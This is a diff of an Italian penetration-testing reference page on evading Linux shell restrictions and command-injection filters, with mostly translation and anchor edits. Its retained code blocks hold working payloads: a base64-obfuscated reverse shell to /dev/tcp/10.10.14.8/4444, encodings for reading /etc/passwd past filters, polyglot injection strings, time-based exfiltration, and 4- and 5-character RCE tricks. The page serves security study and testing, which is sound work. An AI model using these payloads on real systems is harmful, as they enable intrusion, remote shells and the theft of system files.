@@ -1,14 +1,14 @@
-# Bypass delle restrizioni di Linux
+# <span class="translation-source-anchor" id="bypass-linux-restrictions"></span>Aggirare le restrizioni di Linux
 
 {{#include ../../../banners/hacktricks-training.md}}
 
-## Bypass delle limitazioni comuni
+## <span class="translation-source-anchor" id="common-limitations-bypasses"></span>Metodi comuni per aggirare le limitazioni
 
-Le raccolte di command injection e WAF-evasion in PayloadsAllTheThings, il cheat sheet di Bo0oM e i due articoli di Secjuice collegati forniscono un contesto sulle variazioni della sintassi della shell descritte in questa sezione.<sup>[[1]](#references)[[2]](#references)[[3]](#references)[[4]](#references)</sup>
+Le raccolte di command injection e di tecniche per eludere i WAF in PayloadsAllTheThings, il cheat sheet di Bo0oM e i due articoli di Secjuice collegati forniscono un contesto sulle variazioni della sintassi della shell in questa sezione.<sup>[[1]](#references)[[2]](#references)[[3]](#references)[[4]](#references)</sup>
 
-Per individuare un sink della shell e confermare l’esecuzione blind, consulta [Command Injection](../../../pentesting-web/command-injection.md).
+Per individuare un punto di esecuzione della shell e confermare un'esecuzione blind, consulta [Command Injection](../../../pentesting-web/command-injection.md).
 
-### Reverse Shell
+### <span class="translation-source-anchor" id="reverse-shell"></span>Shell inversa
 
 ```bash
 # Double-Base64 payload
@@ -16,7 +16,7 @@ echo "echo $(echo 'bash -i >& /dev/tcp/10.10.14.8/4444 0>&1' | base64 | base64)|
 # echo${IFS}WW1GemFDQXRhU0ErSmlBdlpHVjJMM1JqY0M4eE1DNHhNQzR4TkM0NEx6UTBORFFnTUQ0bU1Rbz0K|ba''se''6''4${IFS}-''d|ba''se''64${IFS}-''d|b''a''s''h
 ```
 
-### Short Rev shell
+### <span class="translation-source-anchor" id="short-rev-shell"></span>Shell inversa breve
 
 ```bash
 #Trick from Dikline
@@ -26,7 +26,7 @@ echo "echo $(echo 'bash -i >& /dev/tcp/10.10.14.8/4444 0>&1' | base64 | base64)|
 exec >&0
 ```
 
-### Percorsi di bypass e parole vietate
+### <span class="translation-source-anchor" id="bypass-paths-and-forbidden-words"></span>Percorsi di aggiramento e parole vietate
 
 ```bash
 # Question mark binary substitution
@@ -88,7 +88,7 @@ whoa # This will throw an error
 !-1!-2 # This will execute whoami
 ```
 
-### Bypass degli spazi vietati
+### <span class="translation-source-anchor" id="bypass-forbidden-spaces"></span>Aggirare il divieto degli spazi
 
 ```bash
 # {form}
@@ -117,20 +117,20 @@ $u $u # This will be saved in the history and can be used as a space, please not
 uname!-1\-a # This equals to uname -a
 ```
 
-### Bypass di backslash e slash
+### <span class="translation-source-anchor" id="bypass-backslash-and-slash"></span>Aggirare il divieto di backslash e slash
 
 ```bash
 cat ${HOME:0:1}etc${HOME:0:1}passwd
 cat $(echo . | tr '!-0' '"-1')etc$(echo . | tr '!-0' '"-1')passwd
 ```
 
-### Bypass delle pipe
+### <span class="translation-source-anchor" id="bypass-pipes"></span>Aggirare il divieto delle pipe
 
 ```bash
 bash<<<$(base64 -d<<<Y2F0IC9ldGMvcGFzc3dkIHwgZ3JlcCAzMw==)
 ```
 
-### Bypass con codifica esadecimale
+### <span class="translation-source-anchor" id="bypass-with-hex-encoding"></span>Aggirare il divieto con la codifica esadecimale
 
 ```bash
 echo -e "\x2f\x65\x74\x63\x2f\x70\x61\x73\x73\x77\x64"
@@ -142,11 +142,11 @@ xxd -r -ps <(echo 2f6574632f706173737764)
 cat `xxd -r -ps <(echo 2f6574632f706173737764)`
 ```
 
-### Nomi di comando senza lettere con quoting ottale
+### <span class="translation-source-anchor" id="letter-free-command-names-with-octal-quoting"></span>Nomi di comando senza lettere con quoting ottale
 
-Il quoting ANSI-C `$'...'` di Bash decodifica le sequenze di escape ottali durante la costruzione di una parola di comando.<sup>[[7]](#references)</sup>
+Il quoting ANSI-C di Bash `$'...'` decodifica le sequenze di escape ottali durante la composizione di una parola di comando.<sup>[[7]](#references)</sup>
 
-Una denylist di lettere può quindi fallire se consente ancora `$`, apici singoli, backslash, cifre e un separatore di comandi. Questo non aggira il filtraggio dell’input passato come argomento dati correttamente quotato.<sup>[[13]](#references)</sup>
+Una denylist di lettere può quindi risultare inefficace se consente ancora `$`, apici singoli, backslash, cifre e un separatore di comandi. Questo non aggira il filtro se l'input viene passato come argomento dati correttamente quotato.<sup>[[13]](#references)</sup>
 
 In questo test locale, `:` rappresenta il comando precedente e `\151\144` viene decodificato in `id`.<sup>[[7]](#references)</sup> Gli argomenti possono essere codificati come parole separate quando è disponibile un separatore di parole.<sup>[[13]](#references)</sup>
 
@@ -154,34 +154,34 @@ In questo test locale, `:` rappresenta il comando precedente e `\151\144` viene 
 :;$'\151\144'
 ```
 
-### Bypass IPs
+### <span class="translation-source-anchor" id="bypass-ips"></span>Aggirare i filtri sugli IP
 
 ```bash
 # Decimal IPs
 127.0.0.1 == 2130706433
 ```
 
-### Esfiltrazione di dati basata sul tempo
+### <span class="translation-source-anchor" id="time-based-data-exfiltration"></span>Esfiltrazione di dati basata sul tempo
 
 ```bash
 time if [ $(whoami|cut -c 1) == s ]; then sleep 5; fi
 ```
 
-### Ottenere caratteri dalle variabili d'ambiente
+### <span class="translation-source-anchor" id="getting-chars-from-env-variables"></span>Ottenere caratteri dalle variabili d'ambiente
 
 ```bash
 echo ${LS_COLORS:10:1} #;
 echo ${PATH:0:1} #/
 ```
 
-### DNS data exfiltration
+### <span class="translation-source-anchor" id="dns-data-exfiltration"></span>Esfiltrazione di dati tramite DNS
 
-Per i callback out-of-band, un servizio in stile Collaborator come Burp Collaborator può indurre un'applicazione bersaglio a interagire con un server esterno; il link [**pingb**](http://pingb.in) esistente viene mantenuto come navigazione storica, non come garanzia di disponibilità attuale.<sup>[[6]](#references)</sup>
+Per le callback fuori banda, un servizio simile a Burp Collaborator può indurre un'applicazione bersaglio a interagire con un server esterno; il collegamento [**pingb**](http://pingb.in) esistente viene mantenuto come navigazione storica, non come affermazione sulla disponibilità attuale.<sup>[[6]](#references)</sup>
 
-### Builtins
+### <span class="translation-source-anchor" id="builtins"></span>Funzioni integrate
 
-In una shell limitata, i builtins disponibili sono l'interfaccia di comandi rimanente per questi esempi; Bash documenta i suoi comandi builtin e la grammatica di esecuzione.<sup>[[7]](#references)</sup> Idea di [**devploit**](https://twitter.com/devploit).\
-Inizia dalla navigazione esistente [**shell builtins**](https://www.gnu.org/software/bash/manual/html_node/Shell-Builtin-Commands.html), poi prova le seguenti tecniche specifiche di Bash:<sup>[[7]](#references)</sup>
+In una shell con restrizioni, i builtin disponibili costituiscono la superficie di comando residua per questi esempi; Bash documenta i propri comandi builtin e la sintassi di esecuzione.<sup>[[7]](#references)</sup> Idea tratta da [**devploit**](https://twitter.com/devploit).\
+Inizia dalla navigazione esistente [**builtin della shell**](https://www.gnu.org/software/bash/manual/html_node/Shell-Builtin-Commands.html), quindi prova le seguenti tecniche specifiche di Bash:<sup>[[7]](#references)</sup>
 
 ```bash
 # Get list of builtins
@@ -235,14 +235,14 @@ export PATH=/tmp:$PATH
 if [ "a" ]; then echo 1; fi # Will print hello!
 ```
 
-### Polyglot command injection
+### <span class="translation-source-anchor" id="polyglot-command-injection"></span>Command injection poliglotta
 
 ```bash
 1;sleep${IFS}9;#${IFS}';sleep${IFS}9;#${IFS}";sleep${IFS}9;#${IFS}
 /*$(sleep 5)`sleep 5``*/-sleep(5)-'/*$(sleep 5)`sleep 5` #*/-sleep(5)||'"||sleep(5)||"/*`*/
 ```
 
-### Regex potenzialmente aggirabili
+### <span class="translation-source-anchor" id="bypass-potential-regexes"></span>Regex potenziali da aggirare
 
 ```bash
 # A regex that only allow letters and numbers might be vulnerable to new line characters
@@ -251,16 +251,16 @@ if [ "a" ]; then echo 1; fi # Will print hello!
 
 ### Bashfuscator
 
-La seguente invocazione utilizza Bashfuscator, un framework open source per l'offuscamento di Bash; il link al repository nel commento del codice è mantenuto per agevolare la navigazione.<sup>[[8]](#references)</sup>
+La seguente invocazione usa Bashfuscator, un framework open source per l’offuscamento di Bash; il link al repository nel commento del codice è mantenuto come riferimento di navigazione.<sup>[[8]](#references)</sup>
 
 ```bash
 # From https://github.com/Bashfuscator/Bashfuscator
 ./bashfuscator -c 'cat /etc/passwd'
 ```
 
-### RCE con 5 caratteri
+### <span class="translation-source-anchor" id="rce-with-5-chars"></span>RCE con 5 caratteri
 
-I seguenti due esempi storici di 5 caratteri sono mantenuti come riproduzioni di challenge: il repository principale della challenge è disponibile su [repository di Orange Tsai](https://github.com/orangetw/My-CTF-Web-Challenges), mentre non è stata verificata l'attuale disponibilità del secondo link al write-up nel code block.<sup>[[9]](#references)</sup>
+I seguenti due esempi storici con 5 caratteri sono mantenuti come riproduzioni di challenge: il repository della challenge principale è disponibile presso [il repository di Orange Tsai](https://github.com/orangetw/My-CTF-Web-Challenges), mentre il secondo link all’analisi nel blocco di codice è un riferimento di navigazione, la cui disponibilità attuale non è stata verificata.<sup>[[9]](#references)</sup>
 
 ```bash
 # From the Orange Tsai BabyFirst Revenge challenge: https://github.com/orangetw/My-CTF-Web-Challenges#babyfirst-revenge
@@ -309,7 +309,7 @@ ln /f*
 ## to it in the current folder
 ```
 
-### RCE con 4 caratteri
+### <span class="translation-source-anchor" id="rce-with-4-chars"></span>RCE con 4 caratteri
 
 ```bash
 # In a similar fashion to the previous bypass this one just need 4 chars to execute commands
@@ -346,23 +346,23 @@ ln /f*
 'sh g'
 ```
 
-## Bypass di Read-Only/Noexec/Distroless
+## <span class="translation-source-anchor" id="read-onlynoexecdistroless-bypass"></span>Aggirare le protezioni di sola lettura/noexec e le immagini distroless
 
-Se ti trovi all'interno di un filesystem con protezioni **read-only e noexec**, oppure in un'immagine **distroless**, l'ambiente impone vincoli di esecuzione documentati da Linux `mount(8)` e dal progetto Distroless; la pagina collegata raccoglie tecniche per aggirarli.<sup>[[11]](#references)[[12]](#references)</sup>
+Se ti trovi all’interno di un filesystem con protezioni di **sola lettura e noexec**, oppure in un’**immagine distroless**, l’ambiente impone vincoli di esecuzione documentati da Linux `mount(8)` e dal progetto Distroless; la pagina collegata raccoglie tecniche per operare entro tali vincoli.<sup>[[11]](#references)[[12]](#references)</sup>
 
 {{#ref}}
 bypass-fs-protections-read-only-no-exec-distroless/
 {{#endref}}
 
-## Bypass di Chroot e altre Jail
+## <span class="translation-source-anchor" id="chroot--other-jails-bypass"></span>Aggirare chroot e altre jail
 
 {{#ref}}
 ../../main-system-information/escaping-from-limited-bash.md
 {{#endref}}
 
-## NOP sled Bash basato su spazi ("Bashsledding")
+## <span class="translation-source-anchor" id="space-based-bash-nop-sled-bashsledding"></span>NOP sled Bash basato sugli spazi («Bashsledding»)
 
-Quando una vulnerabilità consente di controllare parzialmente un argomento che alla fine raggiunge `system()` o un'altra shell, l'offset del payload potrebbe essere incerto. Alan Cao e Will Tan descrivono un caso relativo a un dispositivo embedded con vincoli, in cui un payload per la shell è stato distribuito nella NVRAM mappata in memoria e preceduto da spazi.<sup>[[5]](#references)</sup>
+Quando una vulnerabilità consente di controllare parzialmente un argomento che alla fine raggiunge `system()` o un’altra shell, l’offset del payload può essere incerto. Alan Cao e Will Tan descrivono un caso relativo a un dispositivo embedded con vincoli, in cui un payload di shell è stato distribuito in memoria NVRAM mappata e preceduto da spazi.<sup>[[5]](#references)</sup>
 
 È quindi possibile creare un *NOP sled per Bash* anteponendo al comando effettivo una lunga sequenza di spazi o caratteri di tabulazione; Bash definisce spazi e tabulazioni come caratteri vuoti che separano le parole in un comando semplice.<sup>[[5]](#references)[[7]](#references)</sup>
 
@@ -372,13 +372,13 @@ Quando una vulnerabilità consente di controllare parzialmente un argomento che 
 # 16× spaces ───┘ ↑ real command
 ```
 
-Se una catena ROP (o un altro primitivo di memory corruption) passa un puntatore a una stringa di comando che inizia in un punto qualsiasi del blocco di spazi, Bash può interpretare gli spazi iniziali rimanenti fino a raggiungere il comando; nell’exploit del router citato, questo ha permesso di usare offset incerti della stringa.<sup>[[5]](#references)[[7]](#references)</sup>
+Se una catena ROP (o un altro primitivo di corruzione della memoria) passa un puntatore a una stringa di comando che inizia in un punto qualsiasi del blocco di spazi, Bash può analizzare gli spazi iniziali rimanenti fino a raggiungere il comando; nell’exploit del router citato, questo ha permesso di utilizzare offset di stringa incerti.<sup>[[5]](#references)[[7]](#references)</sup>
 
-I casi d’uso pratici in target embedded con restrizioni includono:<sup>[[5]](#references)</sup>
+I casi d’uso pratici su dispositivi embedded con vincoli includono:<sup>[[5]](#references)</sup>
 
-1. **Blob di configurazione mappati in memoria** (ad es. NVRAM) accessibili da più processi.<sup>[[5]](#references)</sup>
-2. Canali di payload in cui l’attaccante non può scrivere byte NULL per allineare il payload (un adattamento generale del problema dell’allineamento).<sup>[[5]](#references)</sup>
-3. Dispositivi embedded con un ambiente `ash`/`sh` BusyBox ridotto; BusyBox documenta queste shell come applet per sistemi con risorse limitate.<sup>[[10]](#references)</sup>
+1. **Blob di configurazione mappati in memoria** (ad esempio NVRAM) accessibili da più processi.<sup>[[5]](#references)</sup>
+2. Canali di trasmissione del payload in cui l’attaccante non può scrivere byte NULL per allineare il payload (un adattamento generale del problema di allineamento).<sup>[[5]](#references)</sup>
+3. Dispositivi embedded con un ambiente BusyBox `ash`/`sh` essenziale, che BusyBox documenta come applet per sistemi con risorse limitate.<sup>[[10]](#references)</sup>
 
 > 🛠️  Combina questa tecnica con gadget ROP che chiamano `system()` in un laboratorio controllato; la ricerca citata sul router dimostra questa combinazione su hardware con risorse limitate.<sup>[[5]](#references)</sup>
 
@@ -387,16 +387,16 @@ I casi d’uso pratici in target embedded con restrizioni includono:<sup>[[5]](#
 ## <span class="translation-source-anchor" id="references"></span>Riferimenti
 
 - [1] [PayloadsAllTheThings - Iniezione di comandi](https://github.com/swisskyrepo/PayloadsAllTheThings/tree/master/Command%20Injection#exploits)
-- [2] [Bo0oM - Cheat sheet per il bypass dei WAF](https://github.com/Bo0oM/WAF-bypass-Cheat-Sheet)
-- [3] [Tecniche di evasione dei Web Application Firewall (WAF) #2 - theMiddle](https://medium.com/secjuice/web-application-firewall-waf-evasion-techniques-2-125995f3e7b0)
-- [4] [Tecniche di evasione dei Web Application Firewall (WAF) #3 - theMiddle](https://www.secjuice.com/web-application-firewall-waf-evasion/)
-- [5] [Alan Cao e Will Tan — Sfruttare zero-day in hardware abbandonato – blog di Trail of Bits](https://blog.trailofbits.com/2025/07/25/exploiting-zero-days-in-abandoned-hardware/)
+- [2] [Bo0oM - Elenco di trucchi per aggirare i WAF](https://github.com/Bo0oM/WAF-bypass-Cheat-Sheet)
+- [3] [Tecniche di elusione dei firewall per applicazioni web (WAF) n. 2 - theMiddle](https://medium.com/secjuice/web-application-firewall-waf-evasion-techniques-2-125995f3e7b0)
+- [4] [Tecniche di elusione del Web Application Firewall (WAF) n. 3 - theMiddle](https://www.secjuice.com/web-application-firewall-waf-evasion/)
+- [5] [Alan Cao e Will Tan — Sfruttare vulnerabilità zero-day in hardware abbandonato – blog di Trail of Bits](https://blog.trailofbits.com/2025/07/25/exploiting-zero-days-in-abandoned-hardware/)
 - [6] [Burp Collaborator - PortSwigger](https://portswigger.net/burp/documentation/desktop/tools/collaborator)
-- [7] [bash(1) — pagina del manuale Linux](https://man7.org/linux/man-pages/man1/bash.1.html)
+- [7] [bash(1) — pagina del manuale di Linux](https://man7.org/linux/man-pages/man1/bash.1.html)
 - [8] [Bashfuscator](https://github.com/Bashfuscator/Bashfuscator)
-- [9] [My-CTF-Web-Challenges — Orange Tsai](https://github.com/orangetw/My-CTF-Web-Challenges)
+- [9] [Le mie sfide CTF per il web — Orange Tsai](https://github.com/orangetw/My-CTF-Web-Challenges)
 - [10] [BusyBox](https://busybox.net/downloads/BusyBox.html)
-- [11] [mount(8) — pagina del manuale Linux](https://man7.org/linux/man-pages/man8/mount.8.html)
+- [11] [mount(8) — pagina del manuale di Linux](https://man7.org/linux/man-pages/man8/mount.8.html)
 - [12] [Distroless](https://github.com/GoogleContainerTools/distroless)
-- [13] [Dojo CTF #36: resoconto di Shell Escape — YesWeHack](https://www.yeswehack.com/dojo/dojo-ctf-challenge-winners-36)
+- [13] [Dojo CTF n. 36: resoconto di Shell Escape — YesWeHack](https://www.yeswehack.com/dojo/dojo-ctf-challenge-winners-36)
 {{#include ../../../banners/hacktricks-training.md}}
